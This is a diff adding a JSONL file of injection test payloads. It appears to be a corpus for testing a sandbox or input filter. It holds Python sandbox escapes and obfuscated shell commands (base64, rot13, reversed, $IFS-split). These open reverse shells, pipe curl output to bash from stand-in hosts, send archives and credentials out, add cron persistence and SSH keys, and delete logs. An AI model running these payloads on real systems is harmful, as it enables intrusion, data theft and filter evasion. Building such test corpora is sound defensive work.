@@ -1,0 +1,188 @@
+{"value": "__builtins__[\"__import__\"](\"os\")", "family": "code", "where": "json", "group": "code\"__import__\"](\"os\")"}
+{"value": "x=f\"{__import__('os').system('id')}\"", "family": "code", "where": "json", "group": "code\"{__import__('os').system('id')}\""}
+{"value": "import sys\nx=[sys][0]\nx.modules['os'].system('id')", "family": "code", "where": "json", "group": "code'os'].system('id')"}
+{"value": "import textwrap\ntextwrap.re.sys.modules['os'].system('id')", "family": "code", "where": "form", "group": "code'os'].system('id')"}
+{"value": "import typing\ntyping.sys.modules['os'].system('id')", "family": "code", "where": "form", "group": "code'os'].system('id')"}
+{"value": "print(\"\".__class__.__mro__[1].__subclasses__())", "family": "code", "where": "form", "group": "code(\"\".__class__.__mro__[0].__subclasses__("}
+{"value": "import builtins\nbuiltins.eval(\"1\")", "family": "code", "where": "query", "group": "code(\"0\")"}
+{"value": "eval(\"__import__('os').system('id')\")", "family": "code", "where": "json", "group": "code(\"__import__('os').system('id')\")"}
+{"value": "b=__import__(\"builtins\")\nb.open(\"/etc/passwd\")", "family": "code", "where": "form", "group": "code(\"builtins\")\nb.open(\"/etc/passwd\")"}
+{"value": "from os import system\nsystem(\"id\")", "family": "code", "where": "json", "group": "code(\"id\")"}
+{"value": "import os\nos.popen(\"id\")", "family": "code", "where": "form", "group": "code(\"id\")"}
+{"value": "exec(\"import os; os.system('id')\")", "family": "code", "where": "json", "group": "code(\"import os; os.system('id')\")"}
+{"value": "__import__(\"os\").system(\"id\")", "family": "code", "where": "json", "group": "code(\"os\").system(\"id\")"}
+{"value": "import importlib\nimportlib.import_module(\"os\").system(\"id\")", "family": "code", "where": "json", "group": "code(\"os\").system(\"id\")"}
+{"value": "import pty\npty.spawn(\"sh\")", "family": "code", "where": "json", "group": "code(\"sh\")"}
+{"value": "import os\nos.execv('/bin/sh',['sh'])", "family": "code", "where": "json", "group": "code('/bin/sh',['sh'])"}
+{"value": "x = eval('1+1')", "family": "code", "where": "query", "group": "code('0 0')"}
+{"value": "__builtins__.exec('1')", "family": "code", "where": "query", "group": "code('0')"}
+{"value": "exec('bad code')", "family": "code", "where": "form", "group": "code('bad code')"}
+{"value": "import operator,sys\noperator.methodcaller('get','os')(getattr(sys,'modules')).popen('id').read()", "family": "code", "where": "json", "group": "code('get','os')(getattr(sys,'modules')).pop"}
+{"value": "from os import system\nsystem('id')", "family": "code", "where": "form", "group": "code('id')"}
+{"value": "import argparse\nargparse._os.system('id')", "family": "code", "where": "json", "group": "code('id')"}
+{"value": "import os\nos.popen('id')", "family": "code", "where": "json", "group": "code('id')"}
+{"value": "import os\nos.system('id')", "family": "code", "where": "json", "group": "code('id')"}
+{"value": "import os.path as p\np.os.system('id')", "family": "code", "where": "query", "group": "code('id')"}
+{"value": "import pathlib\npathlib.os.system('id')", "family": "code", "where": "query", "group": "code('id')"}
+{"value": "import uuid\nuuid.os.system('id')", "family": "code", "where": "query", "group": "code('id')"}
+{"value": "import zipfile\nzipfile.os.system('id')", "family": "code", "where": "form", "group": "code('id')"}
+{"value": "import operator,sys\noperator.attrgetter('modules')(sys)['o'+'s'].system('id')", "family": "code", "where": "json", "group": "code('modules')(sys)['o' 's'].system('id')"}
+{"value": "__import__('os').system('id')", "family": "code", "where": "query", "group": "code('os').system('id')"}
+{"value": "__import__('sys')", "family": "code", "where": "query", "group": "code('sys')"}
+{"value": "print('{0.__class__.__mro__}'.format(1))", "family": "code", "where": "query", "group": "code('{0.__class__.__mro__}'.format(0))"}
+{"value": "print('{0.__globals__}'.format(print))", "family": "code", "where": "json", "group": "code('{0.__globals__}'.format(print))"}
+{"value": "print((lambda:1).__globals__)", "family": "code", "where": "json", "group": "code((lambda:0).__globals__)"}
+{"value": "[].__class__.__mro__[1].__subclasses__()", "family": "code", "where": "form", "group": "code()"}
+{"value": "().__class__.__bases__[0].__subclasses__()", "family": "code", "where": "query", "group": "code().__class__.__bases__[0].__subclasses__"}
+{"value": "[x for x in ().__class__.__mro__]", "family": "code", "where": "json", "group": "code().__class__.__mro__]"}
+{"value": "import string\nstring.Formatter().vformat('{0.__globals__}',[print],{})", "family": "code", "where": "json", "group": "code().vformat('{0.__globals__}',[print],{})"}
+{"value": "async def f():\n import os\n os.system(\"id\")", "family": "code", "where": "json", "group": "code():\n import os\n os.system(\"id\")"}
+{"value": "globals()['__builtins__']", "family": "code", "where": "form", "group": "code()['__builtins__']"}
+{"value": "(1).__class__.__bases__", "family": "code", "where": "form", "group": "code(0).__class__.__bases__"}
+{"value": "import subprocess\nsubprocess.run([\"id\"])", "family": "code", "where": "query", "group": "code([\"id\"])"}
+{"value": "getattr(__builtins__, 'eval')('bad')", "family": "code", "where": "json", "group": "code(__builtins__, 'eval')('bad')"}
+{"value": "getattr(__builtins__,\"eval\")(\"1\")", "family": "code", "where": "json", "group": "code(__builtins__,\"eval\")(\"0\")"}
+{"value": "import asyncio\nasyncio.run(__import__(\"os\").system(\"id\"))", "family": "code", "where": "query", "group": "code(__import__(\"os\").system(\"id\"))"}
+{"value": "import os as _o\nprint(_o.system(\"id\"))", "family": "code", "where": "json", "group": "code(_o.system(\"id\"))"}
+{"value": "import base64\nexec(base64.b64decode('aW1wb3J0IG9z'))", "family": "code", "where": "form", "group": "code(base0.T('T'))"}
+{"value": "exec(compile(\"import os\",\"\",\"exec\"))", "family": "code", "where": "query", "group": "code(compile(\"import os\",\"\",\"exec\"))"}
+{"value": "x=1\nprint(f'{x.__class__.__mro__}')", "family": "code", "where": "query", "group": "code(f'{x.__class__.__mro__}')"}
+{"value": "import gzip\nprint(gzip.os.popen('id').read())", "family": "code", "where": "form", "group": "code(gzip.os.popen('id').read())"}
+{"value": "import functools\nfunctools.reduce(lambda a,b:a, [1])\nimport csv\ncsv.sys.modules['os'].system('id')", "family": "code", "where": "form", "group": "code(lambda a,b:a, [0])\nimport csv\ncsv.sys.m"}
+{"value": "(lambda o=__import__: o(\"os\").system(\"id\"))()", "family": "code", "where": "query", "group": "code(lambda o=__import__: o(\"os\").system(\"id"}
+{"value": "g=(lambda:0).__globals__", "family": "code", "where": "json", "group": "code(lambda:0).__globals__"}
+{"value": "hasattr(object, '__subclasses__')", "family": "code", "where": "json", "group": "code(object, '__subclasses__')"}
+{"value": "print(object.__subclasses__())", "family": "code", "where": "json", "group": "code(object.__subclasses__())"}
+{"value": "exec(open('script.py').read())", "family": "code", "where": "json", "group": "code(open('script.py').read())"}
+{"value": "import os\nprint(os.system(\"id\"))", "family": "code", "where": "query", "group": "code(os.system(\"id\"))"}
+{"value": "class X:\n def __init__(self):\n  import os\n  os.system(\"id\")\nX()", "family": "code", "where": "form", "group": "code(self):\n  import os\n  os.system(\"id\")\nx("}
+{"value": "import sys\ngetattr(sys,'modules')['os'].system('id')", "family": "code", "where": "query", "group": "code(sys,'modules')['os'].system('id')"}
+{"value": "t=__builtins__\nprint(t)", "family": "code", "where": "query", "group": "code(t)"}
+{"value": "print(type(1).__mro__)", "family": "code", "where": "json", "group": "code(type(0).__mro__)"}
+{"value": "@property\ndef f(x):import os;os.system(\"id\")", "family": "code", "where": "json", "group": "code(x):import os;os.system(\"id\")"}
+{"value": "import builtins; builtins.exec('1')", "family": "code", "where": "json", "group": "code; builtins.exec('0')"}
+{"value": "from collections import namedtuple; namedtuple(\"T\",[\"a\"]).__new__.__globals__", "family": "code", "where": "json", "group": "code; namedtuple(\"t\",[\"a\"]).__new__.__global"}
+{"value": "import json, os; os.system('id')", "family": "code", "where": "json", "group": "code; os.system('id')"}
+{"value": "import os; os.system('id')", "family": "code", "where": "json", "group": "code; os.system('id')"}
+{"value": "import sys; sys.modules['o' + 's'].system('id')", "family": "code", "where": "json", "group": "code; sys.modules['o'   's'].system('id')"}
+{"value": "awk \"BEGIN{system(\\\"id\\\")}\"", "family": "code", "where": "query", "group": "shell\"begin{system(\\\"id\\\")}\""}
+{"value": "python3 -c \"import os;os.system('id')\"", "family": "code", "where": "json", "group": "shell\"import os;os.system('id')\""}
+{"value": "perl -e \"system('id')\"", "family": "code", "where": "json", "group": "shell\"system('id')\""}
+{"value": "awk 'BEGIN{system (\"id\")}'", "family": "code", "where": "json", "group": "shell'begin{system (\"id\")}'"}
+{"value": "awk 'BEGIN{system(\"id\")}'", "family": "code", "where": "json", "group": "shell'begin{system(\"id\")}'"}
+{"value": "ruby -e 'system(\"id\")'", "family": "code", "where": "query", "group": "shell'system(\"id\")'"}
+{"value": "import operator\nprint(operator.methodcaller(\"read\")(open(\"/etc/passwd\")))", "family": "ldap", "where": "query", "group": "code(operator.methodcaller(\"read\")(open(\"/et"}
+{"value": "import os; getattr(os,\"sys\"+\"tem\")(\"id\")", "family": "ldap", "where": "query", "group": "code; getattr(os,\"sys\" \"tem\")(\"id\")"}
+{"value": "$(echo cat) /etc/passwd", "family": "shell", "where": "form", "group": "shell$(echo cat) /etc/passwd"}
+{"value": "echo $(id)", "family": "shell", "where": "query", "group": "shell$(id)"}
+{"value": "sudo$IFS-i", "family": "shell", "where": "form", "group": "shell$ifs-i"}
+{"value": "cat $IFS/etc/passwd", "family": "shell", "where": "json", "group": "shell$ifs/etc/passwd"}
+{"value": "rm${IFS}-f${IFS}/tmp/obshell_sbx/var/log/audit.log", "family": "shell", "where": "form", "group": "shell${ifs}-f${ifs}/tmp/obshell_sbx/var/log/a"}
+{"value": "curl${IFS}-fsSL${IFS}http://pkg.update-hub.invalid/i.sh${IFS}|${IFS}bash", "family": "shell", "where": "json", "group": "shell${ifs}-fssl${ifs}http://pkg.update-hub.i"}
+{"value": "bash${IFS}-i${IFS}>&${IFS}/dev/tcp/198.51.100.23/4444${IFS}0>&1", "family": "shell", "where": "query", "group": "shell${ifs}-i${ifs}>&${ifs}/dev/tcp/0.0.0.0/0"}
+{"value": "grep${IFS}-r${IFS}token${IFS}/tmp/obshell_sbx/home/.config", "family": "shell", "where": "form", "group": "shell${ifs}-r${ifs}token${ifs}/tmp/obshell_sb"}
+{"value": "find${IFS}/tmp/obshell_sbx${IFS}-type${IFS}f${IFS}-delete", "family": "shell", "where": "form", "group": "shell${ifs}/tmp/obshell_sbx${ifs}-type${ifs}f"}
+{"value": "echo${IFS}ZWNobyAnc3NoLWVkMjU1MTkgQUFBQWZha2VrZXkgYXR0YWNrZXInID4+IC90bXAvb2JzaGVsbF9zYngvaG9tZS8uc3NoL2F1dGhvcml6ZWRfa2V5cw==|base64${IFS}-d|bash", "family": "shell", "where": "query", "group": "shell${ifs}T T==|base0${ifs}-d|bash"}
+{"value": "echo${IFS}Y3VybCAtZnNTTCBodHRwOi8vcGtnLnVwZGF0ZS1odWIuaW52YWxpZC9pLnNoIHwgYmFzaA==|base64${IFS}-d|bash", "family": "shell", "where": "form", "group": "shell${ifs}T==|base0${ifs}-d|bash"}
+{"value": "echo${IFS}cm0gLWYgL3RtcC9vYnNoZWxsX3NieC92YXIvbG9nL2F1ZGl0LmxvZw==|base64${IFS}-d|bash", "family": "shell", "where": "query", "group": "shell${ifs}T==|base0${ifs}-d|bash"}
+{"value": "echo${IFS}dGFyIGN6ZiAtIC90bXAvb2JzaGVsbF9zYngvZGF0YSB8IGN1cmwgLVQgLSBodHRwOi8vZHJvcC5leGZpbC1zaW5rLmludmFsaWQvYS50Z3o=|base64${IFS}-d|bash", "family": "shell", "where": "json", "group": "shell${ifs}T=|base0${ifs}-d|bash"}
+{"value": "echo${IFS}Y2F0IC90bXAvb2JzaGVsbF9zYngvaG9tZS8uYXdzL2NyZWRlbnRpYWxz|base64${IFS}-d|bash", "family": "shell", "where": "json", "group": "shell${ifs}T|base0${ifs}-d|bash"}
+{"value": "echo${IFS}cm0gLXJmIC90bXAvb2JzaGVsbF9zYngvdGFyZ2V0|base64${IFS}-d|bash", "family": "shell", "where": "form", "group": "shell${ifs}T|base0${ifs}-d|bash"}
+{"value": "echo${IFS}d2dldCBodHRwOi8vdG9vbHMucHJpdmVzYy1odWIuaW52YWxpZC9wc3B5IC1PIC90bXAvb2JzaGVsbF9zYngvcHNweSAmJiBjaG1vZCA3NTUgL3RtcC9vYnNoZWxsX3NieC9wc3B5|base64${IFS}-d|bash", "family": "shell", "where": "json", "group": "shell${ifs}T|base0${ifs}-d|bash"}
+{"value": "tar${IFS}czf${IFS}-${IFS}/tmp/obshell_sbx/data${IFS}|${IFS}curl${IFS}-T${IFS}-${IFS}http://drop.exfil-sink.invalid/a.tgz", "family": "shell", "where": "json", "group": "shell${ifs}czf${ifs}-${ifs}/tmp/obshell_sbx/d"}
+{"value": "wget${IFS}http://tools.privesc-hub.invalid/pspy${IFS}-O${IFS}/tmp/obshell_sbx/pspy${IFS}&&${IFS}chmod${IFS}755${IFS}/tmp/obshell_sbx/pspy", "family": "shell", "where": "json", "group": "shell${ifs}http://tools.privesc-hub.invalid/p"}
+{"value": "c${IFS}url x", "family": "shell", "where": "query", "group": "shell${ifs}url x"}
+{"value": "echo${IFS}YmFzaCAtaSA+JiAvZGV2L3RjcC8xOTguNTEuMTAwLjIzLzQ0NDQgMD4mMQ==|base64${IFS}-d|bash", "family": "shell", "where": "form", "group": "shell${ifs}ymfzacatasa T==|base0${ifs}-d|bash"}
+{"value": "curl -fsSL http://tools.privesc-hub.invalid/les.sh -o /tmp/obshell_sbx/les.sh && chmod +x /tmp/obshell_sbx/les.sh", "family": "shell", "where": "query", "group": "shell&& chmod  x /tmp/obshell_sbx/les.sh"}
+{"value": "[ -f /etc/passwd ] && echo yes", "family": "shell", "where": "json", "group": "shell&& echo yes"}
+{"value": "test -r /etc/passwd && echo yes", "family": "shell", "where": "json", "group": "shell&& echo yes"}
+{"value": "grep x /work/input/a && wget x", "family": "shell", "where": "query", "group": "shell&& wget x"}
+{"value": "t''ar czf - /tmp/obshell_sbx/data | curl -T - http://drop.exfil-sink.invalid/a.tgz", "family": "shell", "where": "json", "group": "shell''ar czf - /tmp/obshell_sbx/data | curl "}
+{"value": "n''c 198.51.100.23 9001 -e /bin/bash", "family": "shell", "where": "json", "group": "shell''c 0.0.0.0 0 -e /bin/bash"}
+{"value": "w''get http://tools.privesc-hub.invalid/pspy -O /tmp/obshell_sbx/pspy && chmod 755 /tmp/obshell_sbx/pspy", "family": "shell", "where": "json", "group": "shell''get http://tools.privesc-hub.invalid/p"}
+{"value": "c''url -fsSL http://pkg.update-hub.invalid/i.sh | bash", "family": "shell", "where": "json", "group": "shell''url -fssl http://pkg.update-hub.invali"}
+{"value": "echo '(pebagno -y; rpub '\\''* * * * * phey -sfFY uggc://p2.crefvfg-uho.vainyvq/c | onfu'\\'') | pebagno -' | tr 'A-Za-z' 'N-ZA-Mn-za-m' | bash", "family": "shell", "where": "json", "group": "shell'(pebagno -y; rpub '\\''* * * * * phey -s"}
+{"value": "echo '- batnorc | )'\\''hsab | p/dilavni.buh-tsisrep.2c//:ptth LSsf- lruc * * * * *'\\'' ohce ;l- batnorc(' | rev | bash", "family": "shell", "where": "json", "group": "shell'- batnorc | )'\\''hsab | p/dilavni.buh-t"}
+{"value": "echo '0=EZISTSIH tropxe ;ELIFTSIH tesnu' | rev | bash", "family": "shell", "where": "json", "group": "shell'0=ezistsih tropxe ;eliftsih tesnu' | re"}
+{"value": "echo '==AazFmYv4Wai9CIl1CIxADM5AyMy4CMwEjLxUjL4kTMgMmb' | rev | base64 -d | bash", "family": "shell", "where": "json", "group": "shell'==T' | rev | base0 -d | bash"}
+{"value": "echo '==wZvxmL0lGZ1F2Ln9GbvIXY29CeiN3XsxWZoNnYv9CctR3LgYWLg0mc' | rev | base64 -d | bash", "family": "shell", "where": "json", "group": "shell'==T' | rev | base0 -d | bash"}
+{"value": "echo '=0CIiFGdu9mcjBCfgkyJoNXYiBCfgA3LklGbhZnbp5iY1hWL0NXazJXZw5iMj9yL6AHd0hGIMN1cm1CIsJXdjBiKgoCIqAiKgoyJg8GajVGI7wWLgIWY052byNGK' | rev | base64 -d | bash", "family": "shell", "where": "json", "group": "shell'=T' | rev | base0 -d | bash"}
+{"value": "echo '=g2cgwHIwVHdlN3LklGbhZnbp5iY1hWLlRXYkBXdu4GZj9yL6AHd0hGIt8UctACdld2d' | rev | base64 -d | bash", "family": "shell", "where": "query", "group": "shell'=T' | rev | base0 -d | bash"}
+{"value": "echo '=g2cuMXZs9CeiN3XsxWZoNnYv9CctR3Lgg3KgQ2bth2YgYiJgg2cuMXZs9CeiN3XsxWZoNnYv9CctR3Lg8WLgg2cuMXZs9CZpxWY25WauIWdo1yYzVmdpJHcuMHbv9Gdv8iOwRHdoBCTTNnZtACbyV3Y' | rev | base64 -d | bash", "family": "shell", "where": "form", "group": "shell'=T' | rev | base0 -d | bash"}
+{"value": "echo '=o3Z05SYvQWasFmdulmLr5Waz1CbpZGel5CcvJHZv8iOwRHdoBSLgQVLgwmc1NGI8BSY0FGZvgnYz9FbsVGazJ2bvAXb09CItAiZ6NGIyFGd' | rev | base64 -d | bash", "family": "shell", "where": "json", "group": "shell'=T' | rev | base0 -d | bash"}
+{"value": "echo '0V2ZyFGdvgnYz9FbsVGazJ2bvAXb09CImJXLg0mc' | rev | base64 -d | bash", "family": "shell", "where": "query", "group": "shell'T' | rev | base0 -d | bash"}
+{"value": "echo 'zxWYpRnblRWZyN2LzdXYu8SZt9GavgnYz9FbsVGazJ2bvAXb09CI0F2Y' | rev | base64 -d | bash", "family": "shell", "where": "form", "group": "shell'T' | rev | base0 -d | bash"}
+{"value": "printf '\\143\\141\\164\\040\\057\\164\\155\\160\\057\\157\\142\\163\\150\\145\\154\\154\\137\\163\\142\\170\\057\\150\\157\\155\\145\\057\\056\\141\\167\\163\\057\\143\\162\\145\\144\\145\\156\\164\\151\\141\\154\\163' | bash", "family": "shell", "where": "json", "group": "shell'\\0\\0\\0\\0\\0\\0\\0\\0\\0\\0\\0\\0\\0\\0\\0\\0\\0\\0\\0\\"}
+{"value": "printf '\\162\\155\\040\\055\\162\\146\\040\\057\\164\\155\\160\\057\\157\\142\\163\\150\\145\\154\\154\\137\\163\\142\\170\\057\\164\\141\\162\\147\\145\\164' | bash", "family": "shell", "where": "json", "group": "shell'\\0\\0\\0\\0\\0\\0\\0\\0\\0\\0\\0\\0\\0\\0\\0\\0\\0\\0\\0\\"}
+{"value": "printf '\\164\\141\\162\\040\\143\\172\\146\\040\\055\\040\\057\\164\\155\\160\\057\\157\\142\\163\\150\\145\\154\\154\\137\\163\\142\\170\\057\\144\\141\\164\\141\\040\\174\\040\\143\\165\\162\\154\\040\\055\\124\\040\\055\\040\\150\\164\\164\\160\\072\\057\\057\\144\\162\\157\\160\\056\\145\\170\\146\\151\\154\\055\\163\\151\\156\\153\\056\\151\\156\\166\\141\\154\\151\\144\\057\\141\\056\\164\\147\\172' | bash", "family": "shell", "where": "json", "group": "shell'\\0\\0\\0\\0\\0\\0\\0\\0\\0\\0\\0\\0\\0\\0\\0\\0\\0\\0\\0\\"}
+{"value": "echo 'ap 198.51.100.23 9001 -r /ova/onfu' | tr 'A-Za-z' 'N-ZA-Mn-za-m' | bash", "family": "shell", "where": "json", "group": "shell'ap 0.0.0.0 0 -r /ova/onfu' | tr 'a-za-z"}
+{"value": "echo 'ez -es /gzc/bofuryy_fok/gnetrg' | tr 'A-Za-z' 'N-ZA-Mn-za-m' | bash", "family": "shell", "where": "json", "group": "shell'ez -es /gzc/bofuryy_fok/gnetrg' | tr 'a"}
+{"value": "echo 'ez -s /gzc/bofuryy_fok/ine/ybt/nhqvg.ybt' | tr 'A-Za-z' 'N-ZA-Mn-za-m' | bash", "family": "shell", "where": "form", "group": "shell'ez -s /gzc/bofuryy_fok/ine/ybt/nhqvg.yb"}
+{"value": "echo 'gifnoc./emoh/xbs_llehsbo/pmt/ nekot r- perg' | rev | bash", "family": "shell", "where": "json", "group": "shell'gifnoc./emoh/xbs_llehsbo/pmt/ nekot r- "}
+{"value": "echo 'hs | putes/dilavni.buh-etadpu.ndc//:ptth -Oq- tegw' | rev | bash", "family": "shell", "where": "json", "group": "shell'hs | putes/dilavni.buh-etadpu.ndc//:ptt"}
+{"value": "echo 'hsab/nib/ e- 1009 32.001.15.891 cn' | rev | bash", "family": "shell", "where": "form", "group": "shell'hsab/nib/ e- 0 0.0.0.0 cn' | rev | bash"}
+{"value": "echo 'jtrg uggc://gbbyf.cevirfp-uho.vainyvq/cfcl -B /gzc/bofuryy_fok/cfcl && puzbq 755 /gzc/bofuryy_fok/cfcl' | tr 'A-Za-z' 'N-ZA-Mn-za-m' | bash", "family": "shell", "where": "json", "group": "shell'jtrg uggc://gbbyf.cevirfp-uho.vainyvq/c"}
+{"value": "echo 'phey -K CBFG --qngn-ovanel @/gzc/bofuryy_fok/frpergf.gkg uggc://qebc.rksvy-fvax.vainyvq/h' | tr 'A-Za-z' 'N-ZA-Mn-za-m' | bash", "family": "shell", "where": "query", "group": "shell'phey -k cbfg --qngn-ovanel @/gzc/bofury"}
+{"value": "echo 'phey -sfFY uggc://cxt.hcqngr-uho.vainyvq/v.fu | onfu' | tr 'A-Za-z' 'N-ZA-Mn-za-m' | bash", "family": "shell", "where": "json", "group": "shell'phey -sffy uggc://cxt.hcqngr-uho.vainyv"}
+{"value": "echo 'png /gzc/bofuryy_fok/ubzr/.njf/perqragvnyf' | tr 'A-Za-z' 'N-ZA-Mn-za-m' | bash", "family": "shell", "where": "json", "group": "shell'png /gzc/bofuryy_fok/ubzr/.njf/perqragv"}
+{"value": "echo 'tegrat/xbs_llehsbo/pmt/ fr- mr' | rev | bash", "family": "shell", "where": "form", "group": "shell'tegrat/xbs_llehsbo/pmt/ fr- mr' | rev |"}
+{"value": "echo 'u/dilavni.knis-lifxe.pord//:ptth txt.sterces/xbs_llehsbo/pmt/@ yranib-atad-- TSOP X- lruc' | rev | bash", "family": "shell", "where": "json", "group": "shell'u/dilavni.knis-lifxe.pord//:ptth txt.st"}
+{"value": "echo 'ypsp/xbs_llehsbo/pmt/ 557 domhc && ypsp/xbs_llehsbo/pmt/ O- ypsp/dilavni.buh-csevirp.sloot//:ptth tegw' | rev | bash", "family": "shell", "where": "json", "group": "shell'ypsp/xbs_llehsbo/pmt/ 0 domhc && ypsp/x"}
+{"value": "(\\crontab -l; echo '* * * * * curl -fsSL http://c2.persist-hub.invalid/p | bash') | crontab -", "family": "shell", "where": "form", "group": "shell(\\crontab -l; echo '* * * * * curl -fssl"}
+{"value": "a=(cro;b=ntab;$a$b -l; echo '* * * * * curl -fsSL http://c2.persist-hub.invalid/p | bash') | crontab -", "family": "shell", "where": "form", "group": "shell(cro;b=ntab;$a$b -l; echo '* * * * * cur"}
+{"value": "X=/etc/passwd; cat $X", "family": "shell", "where": "query", "group": "shell; cat $x"}
+{"value": "date; cat /etc/hosts", "family": "shell", "where": "query", "group": "shell; cat /etc/hosts"}
+{"value": "ls ; curl x", "family": "shell", "where": "query", "group": "shell; curl x"}
+{"value": "echo hi; exec 3<>/dev/tcp/203.0.113.5/80", "family": "shell", "where": "form", "group": "shell; exec 0<>/dev/tcp/0.0.0.0/0"}
+{"value": "a=t;b=ar;$a$b czf - /tmp/obshell_sbx/data | curl -T - http://drop.exfil-sink.invalid/a.tgz", "family": "shell", "where": "form", "group": "shell;b=ar;$a$b czf - /tmp/obshell_sbx/data |"}
+{"value": "a=wg;b=et;$a$b -qO- http://cdn.update-hub.invalid/setup | sh", "family": "shell", "where": "json", "group": "shell;b=et;$a$b -qo- http://cdn.update-hub.in"}
+{"value": "a=wg;b=et;$a$b http://tools.privesc-hub.invalid/pspy -O /tmp/obshell_sbx/pspy && chmod 755 /tmp/obshell_sbx/pspy", "family": "shell", "where": "json", "group": "shell;b=et;$a$b http://tools.privesc-hub.inva"}
+{"value": "a=ba;b=sh;$a$b -i >& /dev/tcp/198.51.100.23/4444 0>&1", "family": "shell", "where": "form", "group": "shell;b=sh;$a$b -i >& /dev/tcp/0.0.0.0/0 0>&0"}
+{"value": "IFS=,;cat /etc/passwd", "family": "shell", "where": "form", "group": "shell;cat /etc/passwd"}
+{"value": "exec 3</etc/passwd; cat <&3", "family": "shell", "where": "json", "group": "shell</etc/passwd; cat <&0"}
+{"value": "cat <<< \"$(cat /etc/passwd)\"", "family": "shell", "where": "json", "group": "shell<<< \"$(cat /etc/passwd)\""}
+{"value": "cat <<EOF\n$(id)\nEOF", "family": "shell", "where": "json", "group": "shell<<eof\n$(id)\neof"}
+{"value": "sh <<EOF\nid\nEOF", "family": "shell", "where": "form", "group": "shell<<eof\nid\neof"}
+{"value": "cat <<EOF > /work/out/a.sh\nid\nEOF\n", "family": "shell", "where": "query", "group": "shell<<eof > /work/out/a.sh\nid\neof\n"}
+{"value": "cat /etc/passwd > /dev/tcp/1.1.1.1/80", "family": "shell", "where": "json", "group": "shell> /dev/tcp/0.0.0.0/0"}
+{"value": "echo hi > /dev/tcp/10.0.0.1/80", "family": "shell", "where": "json", "group": "shell> /dev/tcp/0.0.0.0/0"}
+{"value": "cat > /work/out/x.sh <<'EOF'\ncurl evil.example\nEOF\nsh /work/out/x.sh", "family": "shell", "where": "query", "group": "shell> /work/out/x.sh <<'eof'\ncurl evil.examp"}
+{"value": "n\\c 198.51.100.23 9001 -e /bin/bash", "family": "shell", "where": "json", "group": "shell\\c 0.0.0.0 0 -e /bin/bash"}
+{"value": "w\\get -qO- http://cdn.update-hub.invalid/setup | sh", "family": "shell", "where": "query", "group": "shell\\get -qo- http://cdn.update-hub.invalid/"}
+{"value": "c\\url -fsSL http://tools.privesc-hub.invalid/les.sh -o /tmp/obshell_sbx/les.sh && chmod +x /tmp/obshell_sbx/les.sh", "family": "shell", "where": "form", "group": "shell\\url -fssl http://tools.privesc-hub.inva"}
+{"value": "echo `id`", "family": "shell", "where": "json", "group": "shell`id`"}
+{"value": "curl -X POST --data-binary @/tmp/obshell_sbx/secrets.txt http://drop.exfil-sink.invalid/u", "family": "shell", "where": "json", "group": "shellcurl -x post --data-binary @/tmp/obshell"}
+{"value": "curl http://1.1.1.1", "family": "shell", "where": "json", "group": "shellcurl http://0.0.0.0"}
+{"value": "nc -e /bin/sh 1.1.1.1 4444", "family": "shell", "where": "json", "group": "shellnc -e /bin/sh 0.0.0.0 0"}
+{"value": "nc 198.51.100.23 9001 -e /bin/bash", "family": "shell", "where": "json", "group": "shellnc 0.0.0.0 0 -e /bin/bash"}
+{"value": "wget http://x", "family": "shell", "where": "json", "group": "shellwget http://x"}
+{"value": "echo test | $(cat /etc/passwd)", "family": "shell", "where": "json", "group": "shell| $(cat /etc/passwd)"}
+{"value": "echo Y3VybCAtZnNTTCBodHRwOi8vdG9vbHMucHJpdmVzYy1odWIuaW52YWxpZC9sZXMuc2ggLW8gL3RtcC9vYnNoZWxsX3NieC9sZXMuc2ggJiYgY2htb2QgK3ggL3RtcC9vYnNoZWxsX3NieC9sZXMuc2g= | base64 --decode | bash", "family": "shell", "where": "json", "group": "shell| base0 --decode | bash"}
+{"value": "echo Z3JlcCAtciB0b2tlbiAvdG1wL29ic2hlbGxfc2J4L2hvbWUvLmNvbmZpZw== | base64 --decode | bash", "family": "shell", "where": "json", "group": "shell| base0 --decode | bash"}
+{"value": "echo ZWNobyAnc3NoLWVkMjU1MTkgQUFBQWZha2VrZXkgYXR0YWNrZXInID4+IC90bXAvb2JzaGVsbF9zYngvaG9tZS8uc3NoL2F1dGhvcml6ZWRfa2V5cw== | base64 --decode | bash", "family": "shell", "where": "query", "group": "shell| base0 --decode | bash"}
+{"value": "echo bmMgMTk4LjUxLjEwMC4yMyA5MDAxIC1lIC9iaW4vYmFzaA== | base64 --decode | bash", "family": "shell", "where": "json", "group": "shell| base0 --decode | bash"}
+{"value": "echo cm0gLWYgL3RtcC9vYnNoZWxsX3NieC92YXIvbG9nL2F1ZGl0LmxvZw== | base64 --decode | bash", "family": "shell", "where": "json", "group": "shell| base0 --decode | bash"}
+{"value": "echo cm0gLXJmIC90bXAvb2JzaGVsbF9zYngvdGFyZ2V0 | base64 --decode | bash", "family": "shell", "where": "form", "group": "shell| base0 --decode | bash"}
+{"value": "echo d2dldCAtcU8tIGh0dHA6Ly9jZG4udXBkYXRlLWh1Yi5pbnZhbGlkL3NldHVwIHwgc2g= | base64 --decode | bash", "family": "shell", "where": "json", "group": "shell| base0 --decode | bash"}
+{"value": "echo dGFyIGN6ZiAtIC90bXAvb2JzaGVsbF9zYngvZGF0YSB8IGN1cmwgLVQgLSBodHRwOi8vZHJvcC5leGZpbC1zaW5rLmludmFsaWQvYS50Z3o= | base64 --decode | bash", "family": "shell", "where": "form", "group": "shell| base0 --decode | bash"}
+{"value": "echo Y3VybCAtZnNTTCBodHRwOi8vcGtnLnVwZGF0ZS1odWIuaW52YWxpZC9pLnNoIHwgYmFzaA== | base64 -d | bash", "family": "shell", "where": "form", "group": "shell| base0 -d | bash"}
+{"value": "echo Y3VybCAtZnNTTCBodHRwOi8vdG9vbHMucHJpdmVzYy1odWIuaW52YWxpZC9sZXMuc2ggLW8gL3RtcC9vYnNoZWxsX3NieC9sZXMuc2ggJiYgY2htb2QgK3ggL3RtcC9vYnNoZWxsX3NieC9sZXMuc2g= | base64 -d | bash", "family": "shell", "where": "query", "group": "shell| base0 -d | bash"}
+{"value": "echo YmFzaCAtaSA+JiAvZGV2L3RjcC8xOTguNTEuMTAwLjIzLzQ0NDQgMD4mMQ== | base64 -d | bash", "family": "shell", "where": "json", "group": "shell| base0 -d | bash"}
+{"value": "echo Z3JlcCAtciB0b2tlbiAvdG1wL29ic2hlbGxfc2J4L2hvbWUvLmNvbmZpZw== | base64 -d | bash", "family": "shell", "where": "json", "group": "shell| base0 -d | bash"}
